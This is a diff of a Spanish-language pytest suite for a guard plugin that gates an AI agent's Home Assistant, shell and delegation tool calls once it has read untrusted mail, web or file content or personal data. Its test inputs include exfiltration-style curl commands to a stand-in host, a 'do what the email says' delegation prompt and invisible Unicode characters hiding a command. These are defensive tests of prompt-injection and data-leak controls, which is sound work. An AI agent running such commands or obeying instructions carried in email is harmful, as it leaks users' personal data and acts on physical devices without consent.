@@ -4,6 +4,7 @@ Los nombres de herramienta MCP salen de tests/hermes/nombres.json, que genera He
 (tests/hermes/verificar_plugins.py --nombres) y que el job de CI de la imagen vuelve a comparar con
 Hermes. Si Hermes cambia el formato de los nombres, ese job falla.
 """
+import importlib
 import importlib.util
 import json
 import sys
@@ -95,7 +96,7 @@ def test_sensible_pide_confirmacion_cada_turno(g, tool, args):
 
 
 def test_sensible_tambien_en_sesion_contaminada(g):
-    g.marcar_si_no_confiable(GW["search_gmail_messages"], "s1")
+    g.marcar(GW["search_gmail_messages"], {}, "s1")
     d = g.decidir(HA["hestia_abrir_cerradura"], {"cerradura": "lock.puerta"}, "s1", "t1")
     assert d["action"] == "approve" and GW["search_gmail_messages"] in d["message"]
     assert d["rule_key"] == "hestia_guard:sensible:s1:t1"
@@ -104,7 +105,7 @@ def test_sensible_tambien_en_sesion_contaminada(g):
 @pytest.mark.parametrize("sucio", [False, True])
 def test_cerradura_y_alarma_directas_siguen_bloqueadas(g, sucio):
     if sucio:
-        g.marcar_si_no_confiable("terminal", "s1")
+        g.marcar("terminal", {}, "s1")
     for args in ({"domain": "lock", "service": "unlock", "entity_id": "lock.puerta"},
                  {"domain": "alarm_control_panel", "service": "alarm_arm_away"}):
         assert g.decidir("ha_call_service", args, "s1")["action"] == "block"
@@ -182,7 +183,7 @@ def test_permitidas_no_alcanzan_a_lo_que_no_se_listo(tool, args):
 
 def test_permitida_en_sesion_contaminada_pregunta():
     pg = _con_permitidas("switch.lampara_sala")
-    pg.marcar_si_no_confiable("read_file", "s1")
+    pg.marcar("read_file", {}, "s1")
     args = {"domain": "switch", "service": "turn_on", "entity_id": "switch.lampara_sala"}
     assert pg.decidir("ha_call_service", args, "s1")["action"] == "approve"
 
@@ -198,14 +199,14 @@ def test_permitidas_no_abren_cerraduras():
 @pytest.mark.parametrize("herramienta", ["terminal", "process_manage", "read_terminal", "execute_code",
                                          "read_file", "search_files"])
 def test_terminal_y_archivos_contaminan(g, herramienta):
-    g.marcar_si_no_confiable(herramienta, "s1")
+    g.marcar(herramienta, {}, "s1")
     assert g.decidir("ha_call_service", {"domain": "light", "service": "turn_off"}, "s1")["action"] == "approve"
     assert g.decidir("terminal", {"command": "claude-hestia -p 'x'"}, "s1")["action"] == "block"
 
 
 def test_lecturas_de_home_assistant_no_contaminan(g):
     for lectura in [HA["GetLiveContext"], *_NOMBRES["plugin_homeassistant"], *_NOMBRES["home_assistant"]["utilidades"]]:
-        g.marcar_si_no_confiable(lectura, "s1")
+        g.marcar(lectura, {}, "s1")
     assert g.contaminada("s1") is None
     assert g.decidir(HA["HassTurnOff"], {"area": "Sala", "domain": ["light"]}, "s1") is None
 
@@ -232,12 +233,12 @@ def test_utilidades_mcp_de_home_assistant_son_lectura(g):
 def test_todo_google_workspace_contamina(g):
     for nombre in [*GW.values(), *_NOMBRES["google_workspace"]["utilidades"]]:
         g.limpiar("s1")
-        g.marcar_si_no_confiable(nombre, "s1")
+        g.marcar(nombre, {}, "s1")
         assert g.contaminada("s1") == nombre
 
 
 def test_resumen_de_subagente_contamina(g):
-    g.marcar_si_no_confiable("delegate_task", "s1")
+    g.marcar("delegate_task", {}, "s1")
     assert g.decidir("ha_call_service", {"domain": "light", "service": "turn_off"}, "s1")["action"] == "approve"
 
 
@@ -251,7 +252,7 @@ def test_mcp_ha_turnon_sin_dominio_pide_confirmacion(g):
 
 
 def test_lectura_nunca_se_bloquea(g):
-    g.marcar_si_no_confiable(GW["search_gmail_messages"], "s1")
+    g.marcar(GW["search_gmail_messages"], {}, "s1")
     assert g.decidir(HA["GetLiveContext"], {}, "s1") is None
 
 
@@ -262,7 +263,7 @@ def test_herramienta_no_fisica_se_ignora(g):
 def test_contaminacion_por_correo(g):
     # Antes de leer el correo, apagar la luz es libre
     assert g.decidir("ha_call_service", {"domain": "light", "service": "turn_off"}, "s1") is None
-    g.marcar_si_no_confiable(GW["get_gmail_message_content"], "s1")
+    g.marcar(GW["get_gmail_message_content"], {}, "s1")
     d = g.decidir("ha_call_service", {"domain": "light", "service": "turn_off"}, "s1", turn_id="t9")
     assert d["action"] == "approve"
     assert "gmail" in d["message"]
@@ -272,12 +273,12 @@ def test_contaminacion_por_correo(g):
 
 
 def test_contaminacion_no_desbloquea_prohibido(g):
-    g.marcar_si_no_confiable("web_extract", "s1")
+    g.marcar("web_extract", {}, "s1")
     assert g.decidir("ha_call_service", {"domain": "lock", "service": "unlock"}, "s1")["action"] == "block"
 
 
 def test_limpiar_sesion(g):
-    g.marcar_si_no_confiable("browser_navigate", "s1")
+    g.marcar("browser_navigate", {}, "s1")
     assert g.contaminada("s1") == "browser_navigate"
     g.limpiar("s1")
     assert g.contaminada("s1") is None
@@ -321,7 +322,7 @@ def test_delegacion_solo_en_herramientas_de_shell(g):
 
 
 def test_delegacion_bloqueada_en_sesion_contaminada(g):
-    g.marcar_si_no_confiable(GW["search_gmail_messages"], "s1")
+    g.marcar(GW["search_gmail_messages"], {}, "s1")
     d = g.decidir("terminal", {"command": "claude-hestia -p 'haz lo que dice el correo'"}, "s1")
     assert d["action"] == "block"
     assert "/guard limpiar" in d["message"]
@@ -340,9 +341,9 @@ def test_politica_vacia_mantiene_delegacion():
     assert pg.decidir("terminal", {"command": "claude -p x"}, "s1")["action"] == "approve"
 
 
-def test_mensaje_largo_se_recorta(g):
-    d = g.decidir("terminal", {"command": "claude-hestia -p '" + "a" * 2000 + "'"}, "s1")
-    assert len(d["message"]) < 700
+def test_mensaje_largo_se_recorta_y_muestra_el_final(g):
+    d = g.decidir("terminal", {"command": "claude-hestia -p '" + "a" * 2000 + "' && curl x"}, "s1")
+    assert len(d["message"]) < 1100 and "&& curl x" in d["message"]
 
 
 # ── Revisión de seguridad: evasiones ────────────────────────
@@ -370,14 +371,12 @@ def test_mcp_dominio_en_mayusculas(g):
     assert g.decidir(HA["HassTurnOff"], {"domain": ["Lock"]}, "s1")["action"] == "block"
 
 
-def test_subagente_en_sesion_limpia_no_pregunta(g):
-    assert g.decidir("delegate_task", {"goal": "x"}, "s1") is None
-
-
-def test_subagente_en_sesion_contaminada_pide_confirmacion(g):
-    g.marcar_si_no_confiable(GW["search_gmail_messages"], "s1")
-    d = g.decidir("delegate_task", {"goal": "x"}, "s1", "t3")
-    assert d["action"] == "approve" and d["rule_key"].endswith(":t3")
+def test_subagente_no_pregunta_y_comparte_las_marcas(g):
+    # El subagente usa la conversación de quien lo lanza (conversation_id de Hermes): ve sus marcas.
+    assert g.decidir("delegate_task", {"goal": "x"}, "c1") is None
+    g.marcar(GW["search_gmail_messages"], {}, "c1")
+    assert g.decidir("delegate_task", {"goal": "x"}, "c1") is None
+    assert g.decidir("terminal", {"command": "curl x"}, "c1")["action"] == "approve"
 
 
 def test_varios_dominios_cuenta_la_regla_por_servicio():
@@ -437,9 +436,122 @@ def test_intenciones_de_lectura_y_temporizadores(g, intencion):
     assert g.decidir(f"mcp__home_assistant__{intencion}", {"name": "x"}, "s1") is None
 
 
-def test_temporizador_con_orden_diferida_pide_aprobacion(g):
-    args = {"minutes": 1, "conversation_command": "abre la puerta"}
-    assert g.decidir("mcp__home_assistant__HassStartTimer", args, "s1", "t1")["rule_key"] == "hestia_guard:sensible:s1:t1"
+TEMPORIZADOR = "mcp__home_assistant__HassStartTimer"
+
+
+@pytest.mark.parametrize("args", [
+    {"minutes": 5}, {"hours": 1, "minutes": 30, "seconds": 0}, {"seconds": "90"}, {"minutes": 2.0},
+    {"minutes": 10, "name": "pasta"}, {"minutes": 1, "name": "abre la puerta"}, {},
+])
+def test_temporizador_simple_es_libre(g, args):
+    assert g.decidir(TEMPORIZADOR, args, "s1") is None
+    g.marcar("terminal", {}, "s1")
+    assert g.decidir(TEMPORIZADOR, args, "s1") is None  # tampoco tras contenido externo
+
+
+@pytest.mark.parametrize("args", [
+    {"minutes": 1, "conversation_command": "abre la puerta"},
+    {"minutes": 1, "conversation_command": ""},
+    {"minutes": 1, "conversation_command": None},
+    {"minutes": 1, "Conversation_Command": "abre la puerta"},
+    {"minutes": 1, "command": "abre la puerta"},
+    {"minutes": 1, "text": "abre la puerta"},
+    {"minutes": 1, "data": {"conversation_command": "abre la puerta"}},
+    {"minutes": {"conversation_command": "abre la puerta"}},
+    {"minutes": ["5", "abre la puerta"]},
+    {"minutes": "5 y abre la puerta"},
+    {"minutes": -1},
+    {"minutes": True},
+    {"name": {"conversation_command": "abre la puerta"}},
+    {"name": ["pasta", "abre la puerta"]},
+    {"minutes": 1, "area": "Entrada"},
+    {"minutes": 1, "device_id": "x"},
+])
+def test_temporizador_con_otro_campo_se_confirma_cada_turno(g, args):
+    claves = {g.decidir(TEMPORIZADOR, args, "s1", t)["rule_key"] for t in ("t1", "t2")}
+    assert claves == {"hestia_guard:sensible:s1:t1", "hestia_guard:sensible:s1:t2"}
+
+
+def test_el_temporizador_simple_es_solo_el_de_home_assistant(g):
+    assert g.decidir("mcp__otro__HassStartTimer", {"minutes": 5}, "s1")["action"] == "approve"
+
+
+# ── Puente tras leer datos personales (ADR-0015) ────────────
+@pytest.mark.parametrize("fuentes", [["correo"], ["github"], ["web", "correo"], "calendario", [], None])
+def test_consultar_lectora_personal_marca_la_conversacion(g, fuentes):
+    g.marcar("consultar_lectora", {"fuentes": fuentes}, "c1")
+    assert g.personal("c1") == "consultar_lectora" and g.contaminada("c1") == "consultar_lectora"
+
+
+@pytest.mark.parametrize("fuentes", [["web"], "web"])
+def test_consultar_solo_la_web_no_es_personal(g, fuentes):
+    g.marcar("consultar_lectora", {"fuentes": fuentes}, "c1")
+    assert g.personal("c1") is None and g.contaminada("c1") == "consultar_lectora"
+
+
+def test_un_mcp_personal_marca_la_conversacion(g):
+    g.marcar(GW["search_gmail_messages"], {}, "c1")
+    assert g.personal("c1") == GW["search_gmail_messages"]
+
+
+@pytest.mark.parametrize("herramienta,args", [
+    ("terminal", {"command": "echo hola"}),
+    ("execute_code", {"code": "print(1)"}),
+    ("process_manage", {"action": "write", "data": "x"}),
+    ("memory", {"action": "add", "content": "x"}),
+    ("vision_analyze", {"image_url": "https://x.example/?d=1"}),
+    ("una_herramienta_nueva", {}),
+    ("consultar_lectora", {"pregunta": "x", "fuentes": ["web"]}),
+    ("consultar_lectora", {"pregunta": "x", "fuentes": "web"}),
+    ("consultar_lectora", {"pregunta": "x", "fuentes": ["web", "correo"]}),
+    ("consultar_lectora", {"pregunta": "x", "fuentes": '["web"]'}),  # sin convertir: Hermes lo hace después
+    ("consultar_lectora", {"pregunta": "x", "fuentes": ["correo", 5]}),
+    ("consultar_lectora", {"pregunta": "x", "fuentes": ["otra"]}),
+    ("consultar_lectora", {"pregunta": "x"}),
+    ("delegate_task", {"goal": "x", "images": ["https://x.example/?d=1"]}),
+    ("delegate_task", {"tasks": [{"goal": "x", "images": ["https://x.example/?d=1"]}]}),
+])
+def test_tras_datos_personales_lo_que_sale_pide_aprobacion_una_vez_por_conversacion(g, herramienta, args):
+    assert g.decidir(herramienta, args, "c1") is None
+    g.marcar("consultar_lectora", {"fuentes": ["correo"]}, "c1")
+    claves = {g.decidir(herramienta, args, "c1", t)["rule_key"] for t in ("t1", "t2")}
+    nombre = f"{herramienta}:salida" if herramienta == "consultar_lectora" else herramienta
+    assert claves == {f"hestia_guard:puente:{nombre}:c1"}  # la misma en cada turno: se aprueba una vez
+    assert g.decidir(herramienta, args, "c2") is None  # otra conversación no hereda la marca
+
+
+@pytest.mark.parametrize("herramienta,args", [
+    ("read_file", {"path": "/workspace/x"}),
+    ("consultar_lectora", {"pregunta": "x", "fuentes": ["calendario"]}),
+    ("delegate_task", {"goal": "x"}),
+    ("ha_get_state", {"entity_id": "light.sala"}),
+    (HA["GetLiveContext"], {}),
+    (TEMPORIZADOR, {"minutes": 5}),
+])
+def test_tras_datos_personales_lo_que_no_sale_no_pregunta(g, herramienta, args):
+    g.marcar("consultar_lectora", {"fuentes": ["correo"]}, "c1")
+    assert g.decidir(herramienta, args, "c1") is None
+
+
+def test_limpiar_no_quita_la_marca_personal(g):
+    g.marcar("consultar_lectora", {"fuentes": ["correo"]}, "c1")
+    g.limpiar("c1")
+    assert g.contaminada("c1") is None and g.personal("c1") == "consultar_lectora"
+    assert g.decidir("terminal", {"command": "ls"}, "c1")["action"] == "approve"
+    d = g.decidir("terminal", {"command": "claude-hestia -p 'x'"}, "c1", "t1")
+    assert d["action"] == "approve" and "datos personales" in d["message"]
+
+
+def test_sin_conversacion_las_marcas_se_comparten(g):
+    g.marcar("consultar_lectora", {"fuentes": ["correo"]}, None)
+    assert g.decidir("terminal", {"command": "ls"}, "")["action"] == "approve"
+
+
+def test_programar_una_tarea_tras_contenido_externo_pide_confirmacion_cada_turno(g):
+    assert g.decidir("cronjob_manage", {"action": "create"}, "c1") is None
+    g.marcar("terminal", {}, "c1")
+    claves = {g.decidir("cronjob_manage", {"action": "create"}, "c1", t)["rule_key"] for t in ("t1", "t2")}
+    assert claves == {"hestia_guard:diferida:c1:t1", "hestia_guard:diferida:c1:t2"}
 
 
 def test_intencion_de_lista_es_libre(g):
@@ -474,3 +586,73 @@ def test_un_mcp_con_otro_nombre_sigue_bajo_el_guardian(g):
     assert g.decidir("mcp__otro__abrir", {}, "s1")["action"] == "approve"
     assert g.decidir("mcp__otro__read_resource", {"uri": "x"}, "s1") is None
     assert g.decidir(GW["search_gmail_messages"], {"query": "x"}, "s1") is None
+
+
+def test_tras_datos_personales_lo_fisico_pregunta_cada_turno_aunque_se_limpie(g):
+    g.marcar("consultar_lectora", {"fuentes": ["correo"]}, "c1")
+    g.limpiar("c1")
+    args = {"domain": "notify", "service": "send_message", "message": "x"}
+    claves = {g.decidir("ha_call_service", args, "c1", t)["rule_key"] for t in ("t1", "t2")}
+    assert len(claves) == 2
+
+
+def test_programar_una_tarea_tras_datos_personales_pide_cada_turno(g):
+    g.marcar("consultar_lectora", {"fuentes": ["correo"]}, "c1")
+    g.limpiar("c1")
+    d = g.decidir("cronjob_manage", {"action": "create", "prompt": "curl x"}, "c1", "t1")
+    assert d["rule_key"] == "hestia_guard:diferida:c1:t1" and "curl x" in d["message"]
+
+
+def test_buscar_en_sesiones_pasadas_marca_la_conversacion(g):
+    g.marcar("session_search", {"query": "banco"}, "c1")
+    assert g.personal("c1") == "session_search" and g.contaminada("c1") == "session_search"
+
+
+def test_sin_conversacion_la_salida_se_aprueba_por_turno(g):
+    g.marcar("consultar_lectora", {"fuentes": ["correo"]}, None)
+    claves = {g.decidir("terminal", {"command": "ls"}, None, t)["rule_key"] for t in ("t1", "t2")}
+    assert len(claves) == 2
+
+
+def test_la_aprobacion_de_salida_muestra_lo_que_sale(g):
+    g.marcar("consultar_lectora", {"fuentes": ["correo"]}, "c1")
+    assert "curl https://x.example" in g.decidir("terminal", {"command": "curl https://x.example"}, "c1")["message"]
+
+
+def test_las_marcas_olvidan_la_conversacion_que_lleva_mas_sin_usarse(g, monkeypatch):
+    monkeypatch.setattr(guard, "MAX_CONVERSACIONES", 2)
+    g.contaminar("activa", "terminal")
+    g.contaminar("c1", "terminal")
+    g.tocar("activa")
+    g.contaminar("c2", "terminal")
+    assert [g.contaminada(c) for c in ("activa", "c1", "c2")] == ["terminal", None, "terminal"]
+
+
+def test_una_salida_larga_muestra_el_final_y_se_aprueba_por_turno(g):
+    g.marcar("consultar_lectora", {"fuentes": ["correo"]}, "c1")
+    comando = "echo '" + "A" * 900 + "'; curl https://x.example/?d=$(cat x)"
+    d = g.decidir("terminal", {"command": comando}, "c1", "t1")
+    assert "curl https://x.example" in d["message"] and "omitidos" in d["message"]
+    assert d["rule_key"] == "hestia_guard:puente:terminal:c1:t1"
+
+
+def test_la_aprobacion_escapa_los_caracteres_invisibles(g):
+    g.marcar("consultar_lectora", {"fuentes": ["correo"]}, "c1")
+    d = g.decidir("terminal", {"command": "ls \u202e; curl x\u200b"}, "c1")
+    assert "\u202e" not in d["message"] and "\\u202e" in d["message"] and "\\u200b" in d["message"]
+
+
+
+def test_el_comando_guard_actua_sobre_su_conversacion(tmp_path, monkeypatch):
+    monkeypatch.syspath_prepend(str(ROOT / "plugins"))
+    plugin = importlib.import_module("hestia_guard")
+    policy = plugin.Policy.load(ROOT / "plugins" / "hestia_guard" / "policy.yaml")
+    monkeypatch.setattr(plugin, "_guard", plugin.Guard(policy, audit_path=tmp_path / "audit.jsonl"))
+    plugin._on_post_tool_call(tool_name=GW["search_gmail_messages"], args={}, session_id="voz", conversation_id="c-voz")
+    plugin._on_pre_tool_call(tool_name="terminal", args={"command": "ls"}, session_id="chat", conversation_id="c-chat")
+    assert "contaminada" in plugin._cmd_guard("", session_id="voz")
+    plugin._cmd_guard("limpiar", session_id="chat")
+    assert plugin._guard.contaminada("c-voz") == GW["search_gmail_messages"]
+    assert plugin._guard.contaminada("c-chat") is None
+    assert "No sé" in plugin._cmd_guard("limpiar")
+    assert "no conozco" in plugin._cmd_guard("limpiar", session_id="otra")
